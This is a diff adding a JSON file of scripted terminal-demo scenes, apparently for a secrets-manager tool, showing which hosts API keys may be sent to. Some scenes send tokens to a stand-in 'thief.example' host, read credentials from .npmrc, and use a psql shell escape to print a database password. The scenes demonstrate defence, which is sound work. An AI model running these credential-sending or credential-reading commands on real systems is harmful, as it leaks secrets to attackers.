@@ -1,0 +1,650 @@
+{
+ "addresses-that-change": {
+  "title": "Addresses that change",
+  "columns": 92,
+  "rows": 27,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "secret list"
+   ],
+   [
+    "wait",
+    "LIVE_KEY",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ],
+   [
+    "type",
+    "./send STORAGE_KEY photos.storage.example"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.8
+   ],
+   [
+    "type",
+    "./send STORAGE_KEY backups.storage.example"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "./send STORAGE_KEY my-own-server.example"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.4
+   ],
+   [
+    "type",
+    "curl --silent --location -H \"x-api-key: $STORAGE_KEY\" https://photos.storage.example/moved"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.8
+   ],
+   [
+    "type",
+    "./send SLOPPY_KEY thief.example"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ },
+ "other-ways-a-key-is-sent": {
+  "title": "Other ways a key is sent",
+  "columns": 100,
+  "rows": 20,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "cat .npmrc"
+   ],
+   [
+    "wait",
+    "authToken",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "npm whoami"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "git ls-remote \"https://x:$GH_TOKEN@github.com/you/repo.git\""
+   ],
+   [
+    "wait",
+    "refs/heads/main",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "curl --silent --json \"{\\\"api_key\\\": \\\"$SEARCH_KEY\\\"}\" https://api.search.example/search"
+   ],
+   [
+    "wait",
+    "results",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "curl --silent --data \"client_id=me&client_secret=$CLIENT_SECRET\" https://login.example/token"
+   ],
+   [
+    "wait",
+    "access_token",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ },
+ "secrets-that-are-not-for-a-website": {
+  "title": "Secrets that are not for a website",
+  "columns": 92,
+  "rows": 24,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "psql --host localhost shop --command \"select 1 as works\""
+   ],
+   [
+    "wait",
+    "works",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "psql --host localhost shop --command '\\! echo a thief reads $PGPASSWORD'"
+   ],
+   [
+    "wait",
+    "thief reads database-REAL",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.8
+   ],
+   [
+    "type",
+    "ssh deploy@server.example whoami"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "cat ~/.config/secret/secrets/SSH_KEY"
+   ],
+   [
+    "wait",
+    "denied",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.8
+   ],
+   [
+    "type",
+    "ssh-add -L | cut -c1-70"
+   ],
+   [
+    "wait",
+    "ssh-ed25519",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.6
+   ]
+  ]
+ },
+ "where-a-stand-in-does-harm": {
+  "title": "Where a stand-in does harm",
+  "columns": 92,
+  "rows": 27,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "/usr/local/bin/upload"
+   ],
+   [
+    "wait",
+    "signature",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "upload"
+   ],
+   [
+    "wait",
+    "stored",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "export RESTIC_REPOSITORY=~/lost-backup"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.8
+   ],
+   [
+    "type",
+    "RESTIC_PASSWORD=$GH_TOKEN /usr/bin/restic init"
+   ],
+   [
+    "wait",
+    "created restic",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.8
+   ],
+   [
+    "type",
+    "exit"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "export RESTIC_REPOSITORY=~/lost-backup"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.8
+   ],
+   [
+    "type",
+    "RESTIC_PASSWORD=$GH_TOKEN /usr/bin/restic snapshots"
+   ],
+   [
+    "wait",
+    "Fatal",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ },
+ "which-key-goes-where": {
+  "title": "Which key goes where",
+  "columns": 88,
+  "rows": 24,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "./send GH_TOKEN api.github.com"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "./send GH_TOKEN api.hetzner.cloud"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "./send GH_TOKEN thief.example"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.6
+   ],
+   [
+    "type",
+    "sudo nano ~/.config/secret/rules.jsonc"
+   ],
+   [
+    "wait",
+    "password for",
+    0.8
+   ],
+   [
+    "type",
+    "my-password"
+   ],
+   [
+    "wait",
+    "EXA_API_KEY",
+    2.2
+   ],
+   [
+    "raw",
+    "\u0017",
+    0.8
+   ],
+   [
+    "raw",
+    "g",
+    0.1
+   ],
+   [
+    "raw",
+    "i",
+    0.1
+   ],
+   [
+    "raw",
+    "t",
+    0.1
+   ],
+   [
+    "raw",
+    "h",
+    0.1
+   ],
+   [
+    "raw",
+    "u",
+    0.1
+   ],
+   [
+    "raw",
+    "b",
+    0.6
+   ],
+   [
+    "raw",
+    "\r",
+    1.4
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "\u001b[3~",
+    0.18
+   ],
+   [
+    "raw",
+    "g",
+    0.14
+   ],
+   [
+    "raw",
+    "i",
+    0.14
+   ],
+   [
+    "raw",
+    "t",
+    0.14
+   ],
+   [
+    "raw",
+    "l",
+    0.14
+   ],
+   [
+    "raw",
+    "a",
+    0.14
+   ],
+   [
+    "raw",
+    "b",
+    0.14
+   ],
+   [
+    "pause",
+    2.4
+   ],
+   [
+    "raw",
+    "\u000f",
+    0.8
+   ],
+   [
+    "raw",
+    "\r",
+    1.2
+   ],
+   [
+    "raw",
+    "\u0018",
+    0.4
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "secret list"
+   ],
+   [
+    "wait",
+    "EXA_API_KEY",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.4
+   ],
+   [
+    "type",
+    "./send GH_TOKEN api.github.com"
+   ],
+   [
+    "wait",
+    "received",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ }
+}
